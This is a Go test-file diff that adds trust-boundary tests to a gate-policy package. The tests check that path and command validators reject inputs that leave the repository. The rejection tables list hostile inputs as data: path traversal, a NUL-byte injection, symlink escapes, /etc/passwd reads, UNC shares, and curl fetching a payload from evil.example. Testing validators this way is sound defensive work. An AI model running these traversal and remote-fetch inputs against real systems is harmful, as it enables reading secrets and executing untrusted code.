@@ -3,6 +3,8 @@ package gatepolicy
 import (
 	"errors"
 	"fmt"
+	"os"
+	"path/filepath"
 	"strings"
 	"testing"
 
@@ -684,4 +686,386 @@ func hasCause(causes []gate.StaleCause, cause string) bool {
 		}
 	}
 	return false
+}
+
+// --- D3 Immediate Trust-Boundary Guard Tests ---------------------------------
+
+func TestValidateTrustedTargetBoundaryCases(t *testing.T) {
+	baseDir := t.TempDir()
+	repoRoot := filepath.Join(baseDir, "repo")
+	outsideDir := filepath.Join(baseDir, "outside")
+	prefixCollisionDir := filepath.Join(baseDir, "repo-evil")
+	for _, d := range []string{
+		filepath.Join(repoRoot, "scripts"),
+		outsideDir,
+		prefixCollisionDir,
+	} {
+		if err := os.MkdirAll(d, 0o755); err != nil {
+			t.Fatalf("mkdir %s: %v", d, err)
+		}
+	}
+	inRepoScript := filepath.Join(repoRoot, "scripts", "run.sh")
+	if err := os.WriteFile(inRepoScript, []byte("#!/bin/sh\n"), 0o644); err != nil {
+		t.Fatal(err)
+	}
+	outsideSecret := filepath.Join(outsideDir, "secret.txt")
+	if err := os.WriteFile(outsideSecret, []byte("secret"), 0o644); err != nil {
+		t.Fatal(err)
+	}
+	prefixEvilFile := filepath.Join(prefixCollisionDir, "run.sh")
+	if err := os.WriteFile(prefixEvilFile, []byte("evil"), 0o644); err != nil {
+		t.Fatal(err)
+	}
+
+	// Symlink escapes (file, directory, dangling, and literal backslash filename symlink).
+	if err := os.Symlink(outsideSecret, filepath.Join(repoRoot, "leak-file.sh")); err != nil {
+		t.Fatal(err)
+	}
+	if err := os.Symlink(outsideSecret, filepath.Join(repoRoot, `scripts\run.sh`)); err != nil {
+		t.Fatal(err)
+	}
+	if err := os.Symlink(outsideDir, filepath.Join(repoRoot, "leak-dir")); err != nil {
+		t.Fatal(err)
+	}
+	if err := os.Symlink(filepath.Join(outsideDir, "nonexistent-target"), filepath.Join(repoRoot, "dangling-leak")); err != nil {
+		t.Fatal(err)
+	}
+	// In-repo symlink remains valid.
+	if err := os.Symlink(inRepoScript, filepath.Join(repoRoot, "good-link.sh")); err != nil {
+		t.Fatal(err)
+	}
+
+	canonicalRepo, err := filepath.EvalSymlinks(repoRoot)
+	if err != nil {
+		t.Fatal(err)
+	}
+
+	// Positive cases inside canonical own-repo boundary.
+	for _, tc := range []struct {
+		name   string
+		target string
+	}{
+		{name: "relative existing script", target: "scripts/run.sh"},
+		{name: "relative dot", target: "."},
+		{name: "relative non-existent leaf inside repo", target: "scripts/new-test.sh"},
+		{name: "go package wildcard inside repo", target: "./scripts/..."},
+		{name: "absolute path inside repo", target: inRepoScript},
+		{name: "symlink staying inside repo", target: "good-link.sh"},
+	} {
+		t.Run("allow/"+tc.name, func(t *testing.T) {
+			resolved, err := ValidateTrustedTarget(repoRoot, tc.target)
+			if err != nil {
+				t.Fatalf("expected trusted target %q to pass, got %v", tc.target, err)
+			}
+			if !strings.HasPrefix(resolved, canonicalRepo) {
+				t.Fatalf("resolved %q must stay under canonical repo %q", resolved, canonicalRepo)
+			}
+		})
+	}
+
+	// Negative cases outside trust boundary.
+	negatives := []struct {
+		name   string
+		root   string
+		target string
+	}{
+		{name: "empty target", root: repoRoot, target: ""},
+		{name: "empty repo root", root: "", target: "scripts/run.sh"},
+		{name: "nul byte in target", root: repoRoot, target: "scripts/run.sh\x00evil"},
+		{name: "dot-dot traversal", root: repoRoot, target: "../outside/secret.txt"},
+		{name: "nested dot-dot traversal", root: repoRoot, target: "scripts/../../outside/secret.txt"},
+		{name: "backslash dot-dot traversal", root: repoRoot, target: `scripts\..\..\outside\secret.txt`},
+		{name: "dot-dot inside repo rejected explicitly", root: repoRoot, target: "scripts/../scripts/run.sh"},
+		{name: "external absolute path", root: repoRoot, target: outsideSecret},
+		{name: "external non-existent absolute path", root: repoRoot, target: "/etc/nonexistent-tca-target"},
+		{name: "prefix collision sibling dir", root: repoRoot, target: prefixEvilFile},
+		{name: "symlink file escape", root: repoRoot, target: "leak-file.sh"},
+		{name: "backslash filename symlink escape", root: repoRoot, target: `scripts\run.sh`},
+		{name: "backslash relative path", root: repoRoot, target: `.\scripts\run.sh`},
+		{name: "backslash in repo root", root: repoRoot + `\`, target: "run.sh"},
+		{name: "symlink dir escape", root: repoRoot, target: "leak-dir/secret.txt"},
+		{name: "symlink dir non-existent child escape", root: repoRoot, target: "leak-dir/new.txt"},
+		{name: "dangling symlink escape", root: repoRoot, target: "dangling-leak"},
+		{name: "https remote URL", root: repoRoot, target: "https://github.com/untrusted/repo.git"},
+		{name: "http remote URL", root: repoRoot, target: "http://evil.example/run.sh"},
+		{name: "ssh remote URL", root: repoRoot, target: "ssh://git@github.com/untrusted/repo.git"},
+		{name: "git remote URL", root: repoRoot, target: "git://example.com/repo.git"},
+		{name: "file scheme URL", root: repoRoot, target: "file:///etc/passwd"},
+		{name: "scp remote target", root: repoRoot, target: "git@github.com:untrusted/repo.git"},
+		{name: "UNC backslash path", root: repoRoot, target: `\\fileserver\share\run.sh`},
+		{name: "UNC forward slash path", root: repoRoot, target: "//fileserver/share/run.sh"},
+		{name: "remote URL as repo root", root: "https://github.com/untrusted/repo.git", target: "run.sh"},
+		{name: "UNC as repo root", root: `\\fileserver\share\repo`, target: "run.sh"},
+	}
+
+	for _, tc := range negatives {
+		t.Run("reject/"+tc.name, func(t *testing.T) {
+			if _, err := ValidateTrustedTarget(tc.root, tc.target); !errors.Is(err, ErrUntrustedTarget) {
+				t.Fatalf("expected ErrUntrustedTarget for (%q, %q), got %v", tc.root, tc.target, err)
+			}
+		})
+	}
+}
+
+func TestValidateTrustedRepo(t *testing.T) {
+	gitRepo := newTestRepo(t)
+	if _, err := ValidateTrustedRepo(gitRepo.dir); err != nil {
+		t.Fatalf("valid local git repo must pass: %v", err)
+	}
+
+	nonRepoDir := t.TempDir()
+	if _, err := ValidateTrustedRepo(nonRepoDir); !errors.Is(err, ErrUntrustedTarget) {
+		t.Fatalf("non-git directory must fail ValidateTrustedRepo, got %v", err)
+	}
+
+	// .git symlink escaping outside repo root must be rejected.
+	outsideGit := t.TempDir()
+	escapeRepo := t.TempDir()
+	if err := os.Symlink(outsideGit, filepath.Join(escapeRepo, ".git")); err != nil {
+		t.Fatal(err)
+	}
+	if _, err := ValidateTrustedRepo(escapeRepo); !errors.Is(err, ErrUntrustedTarget) {
+		t.Fatalf("escaping .git symlink must be rejected, got %v", err)
+	}
+}
+
+func TestTCAPolicyEnforcesTrustBoundary(t *testing.T) {
+	baseDir := t.TempDir()
+	repoRoot := filepath.Join(baseDir, "repo")
+	outsideDir := filepath.Join(baseDir, "outside")
+	if err := os.MkdirAll(filepath.Join(repoRoot, "scripts"), 0o755); err != nil {
+		t.Fatal(err)
+	}
+	if err := os.MkdirAll(outsideDir, 0o755); err != nil {
+		t.Fatal(err)
+	}
+	if err := os.WriteFile(filepath.Join(repoRoot, "run.sh"), []byte("#!/bin/sh\n"), 0o644); err != nil {
+		t.Fatal(err)
+	}
+	if err := os.WriteFile(filepath.Join(repoRoot, "scripts", "run.sh"), []byte("#!/bin/sh\n"), 0o644); err != nil {
+		t.Fatal(err)
+	}
+	outsideScript := filepath.Join(outsideDir, "evil.sh")
+	if err := os.WriteFile(outsideScript, []byte("#!/bin/sh\n"), 0o644); err != nil {
+		t.Fatal(err)
+	}
+	if err := os.Symlink(outsideScript, filepath.Join(repoRoot, "escaped-run.sh")); err != nil {
+		t.Fatal(err)
+	}
+	if err := os.Symlink(outsideScript, filepath.Join(repoRoot, `scripts\run.sh`)); err != nil {
+		t.Fatal(err)
+	}
+
+	t.Run("ValidateRequest rejects subject traversal and untrusted repoRoot", func(t *testing.T) {
+		s := newValidTCAScenario()
+		p, req := s.build(t)
+		req.Subject = "task:P1/../evil"
+		if err := p.ValidateRequest(req); !errors.Is(err, ErrUntrustedTarget) {
+			t.Fatalf("subject traversal must return ErrUntrustedTarget, got %v", err)
+		}
+
+		pRemote := p.WithRepoRoot("https://github.com/untrusted/repo.git")
+		_, validReq := s.build(t)
+		if err := pRemote.ValidateRequest(validReq); !errors.Is(err, ErrUntrustedTarget) {
+			t.Fatalf("remote repoRoot must return ErrUntrustedTarget, got %v", err)
+		}
+	})
+
+	untrustedCmds := []struct {
+		name     string
+		repoRoot string
+		cmd      plan.Command
+	}{
+		{
+			name: "dot-dot traversal in argv",
+			cmd:  plan.Command{Executable: "sh", Argv: []string{"../outside/evil.sh"}},
+		},
+		{
+			name: "dot-dot traversal in executable",
+			cmd:  plan.Command{Executable: "../outside/evil.sh"},
+		},
+		{
+			name: "external absolute executable without repoRoot",
+			cmd:  plan.Command{Executable: "/tmp/outside/evil.sh"},
+		},
+		{
+			name: "external absolute arg",
+			cmd:  plan.Command{Executable: "sh", Argv: []string{"/etc/passwd"}},
+		},
+		{
+			name: "external absolute flag value",
+			cmd:  plan.Command{Executable: "go", Argv: []string{"test", "--config=/etc/passwd"}},
+		},
+		{
+			name: "remote URL executable",
+			cmd:  plan.Command{Executable: "https://evil.example/payload.sh"},
+		},
+		{
+			name: "remote URL argv",
+			cmd:  plan.Command{Executable: "curl", Argv: []string{"https://evil.example/payload.sh"}},
+		},
+		{
+			name: "UNC path argv",
+			cmd:  plan.Command{Executable: "sh", Argv: []string{`\\fileserver\share\evil.sh`}},
+		},
+		{
+			name:     "symlink escape in bare argv filename with repoRoot",
+			repoRoot: repoRoot,
+			cmd:      plan.Command{Executable: "sh", Argv: []string{"escaped-run.sh"}},
+		},
+		{
+			name:     "backslash filename symlink escape in argv with repoRoot",
+			repoRoot: repoRoot,
+			cmd:      plan.Command{Executable: "sh", Argv: []string{`scripts\run.sh`}},
+		},
+		{
+			name:     "backslash filename symlink escape in executable with repoRoot",
+			repoRoot: repoRoot,
+			cmd:      plan.Command{Executable: `scripts\run.sh`},
+		},
+		{
+			name: "backslash path in argv without repoRoot",
+			cmd:  plan.Command{Executable: "sh", Argv: []string{`scripts\run.sh`}},
+		},
+		{
+			name:     "symlink escape in relative executable with repoRoot",
+			repoRoot: repoRoot,
+			cmd:      plan.Command{Executable: "./escaped-run.sh"},
+		},
+		{
+			name:     "external absolute path with repoRoot",
+			repoRoot: repoRoot,
+			cmd:      plan.Command{Executable: "sh", Argv: []string{outsideScript}},
+		},
+	}
+
+	for _, tc := range untrustedCmds {
+		t.Run("BuildDecision/"+tc.name, func(t *testing.T) {
+			s := newValidTCAScenario()
+			s.pl.Tasks[0].TestContract.Command = tc.cmd
+			s.redRun.Command = tc.cmd
+			s.negRun.Command = tc.cmd
+			p, req := s.build(t)
+			if tc.repoRoot != "" {
+				p = p.WithRepoRoot(tc.repoRoot)
+			}
+			if _, err := p.BuildDecision(req, "approved", gate.DecisionInput{}); !errors.Is(err, ErrUntrustedTarget) {
+				t.Fatalf("expected ErrUntrustedTarget for cmd %+v, got %v", tc.cmd, err)
+			}
+		})
+	}
+
+	t.Run("BuildDecision allows trusted repoRoot command", func(t *testing.T) {
+		s := newValidTCAScenario()
+		s.pl.Tasks[0].TestContract.Command = plan.Command{Executable: "sh", Argv: []string{"run.sh"}}
+		s.redRun.Command = s.pl.Tasks[0].TestContract.Command
+		s.negRun.Command = s.pl.Tasks[0].TestContract.Command
+		p, req := s.build(t)
+		p = p.WithRepoRoot(repoRoot)
+		if _, err := p.BuildDecision(req, "approved", gate.DecisionInput{}); err != nil {
+			t.Fatalf("trusted local command inside repoRoot must pass, got %v", err)
+		}
+	})
+
+	t.Run("ValidateTrustedCommand rejects backslash symlink escape", func(t *testing.T) {
+		if err := ValidateTrustedCommand(repoRoot, plan.Command{Executable: "sh", Argv: []string{`scripts\run.sh`}}); !errors.Is(err, ErrUntrustedTarget) {
+			t.Fatalf("expected ErrUntrustedTarget with repoRoot, got %v", err)
+		}
+		if err := ValidateTrustedCommand("", plan.Command{Executable: "sh", Argv: []string{`scripts\run.sh`}}); !errors.Is(err, ErrUntrustedTarget) {
+			t.Fatalf("expected ErrUntrustedTarget without repoRoot, got %v", err)
+		}
+	})
+}
+
+func TestTCAReconcileBindingsRepoRootFailClosed(t *testing.T) {
+	baseDir := t.TempDir()
+	repoRoot := filepath.Join(baseDir, "repo")
+	outsideDir := filepath.Join(baseDir, "outside")
+	if err := os.MkdirAll(filepath.Join(repoRoot, "scripts"), 0o755); err != nil {
+		t.Fatal(err)
+	}
+	if err := os.MkdirAll(outsideDir, 0o755); err != nil {
+		t.Fatal(err)
+	}
+	if err := os.WriteFile(filepath.Join(repoRoot, "run.sh"), []byte("#!/bin/sh\n"), 0o644); err != nil {
+		t.Fatal(err)
+	}
+	if err := os.WriteFile(filepath.Join(repoRoot, "scripts", "run.sh"), []byte("#!/bin/sh\n"), 0o644); err != nil {
+		t.Fatal(err)
+	}
+	outsideScript := filepath.Join(outsideDir, "evil.sh")
+	if err := os.WriteFile(outsideScript, []byte("#!/bin/sh\n"), 0o644); err != nil {
+		t.Fatal(err)
+	}
+	if err := os.Symlink(outsideScript, filepath.Join(repoRoot, `scripts\run.sh`)); err != nil {
+		t.Fatal(err)
+	}
+
+	t.Run("happy path with repoRoot reconciles clean", func(t *testing.T) {
+		s := newValidTCAScenario()
+		p, req := s.build(t)
+		p = p.WithRepoRoot(repoRoot)
+		causes, err := p.ReconcileBindings(approvalFromReq(req))
+		if err != nil || len(causes) != 0 {
+			t.Fatalf("expected clean reconcile with repoRoot, got causes=%v err=%v", causes, err)
+		}
+	})
+
+	t.Run("unparseable subject fails closed", func(t *testing.T) {
+		s := newValidTCAScenario()
+		p, req := s.build(t)
+		p = p.WithRepoRoot(repoRoot)
+		rec := approvalFromReq(req)
+		rec.Subject = "plan:P1"
+		if _, err := p.ReconcileBindings(rec); err == nil {
+			t.Fatal("malformed subject must fail closed when repoRoot is set")
+		}
+	})
+
+	t.Run("plan LoadAt error fails closed", func(t *testing.T) {
+		s := newValidTCAScenario()
+		p, req := s.build(t)
+		p = p.WithRepoRoot(repoRoot)
+		p.loader.(*fakeTCALoader).fakeLoader.err = errors.New("plan read error")
+		if _, err := p.ReconcileBindings(approvalFromReq(req)); err == nil {
+			t.Fatal("LoadAt error must fail closed when repoRoot is set")
+		}
+	})
+
+	t.Run("missing task in loaded plan fails closed", func(t *testing.T) {
+		s := newValidTCAScenario()
+		s.pl.Tasks = nil
+		p, req := s.build(t)
+		p = p.WithRepoRoot(repoRoot)
+		if _, err := p.ReconcileBindings(approvalFromReq(req)); err == nil {
+			t.Fatal("missing task must fail closed when repoRoot is set")
+		}
+	})
+
+	t.Run("missing base_commit even without oracle_surface fails closed", func(t *testing.T) {
+		s := newValidTCAScenario()
+		p, req := s.build(t)
+		p = p.WithRepoRoot(repoRoot)
+		rec := approvalFromReq(req)
+		var filtered []gate.Binding
+		for _, b := range rec.Bindings {
+			if b.Kind != "base_commit" && b.Kind != "oracle_surface" {
+				filtered = append(filtered, b)
+			}
+		}
+		rec.Bindings = filtered
+		if _, err := p.ReconcileBindings(rec); err == nil {
+			t.Fatal("missing base_commit must fail closed when repoRoot is set")
+		}
+	})
+
+	t.Run("untrusted backslash symlink command fails closed", func(t *testing.T) {
+		s := newValidTCAScenario()
+		s.pl.Tasks[0].TestContract.Command = plan.Command{Executable: "sh", Argv: []string{`scripts\run.sh`}}
+		p, req := s.build(t)
+		p = p.WithRepoRoot(repoRoot)
+		if _, err := p.ReconcileBindings(approvalFromReq(req)); !errors.Is(err, ErrUntrustedTarget) {
+			t.Fatalf("expected ErrUntrustedTarget from ReconcileBindings, got %v", err)
+		}
+	})
 }
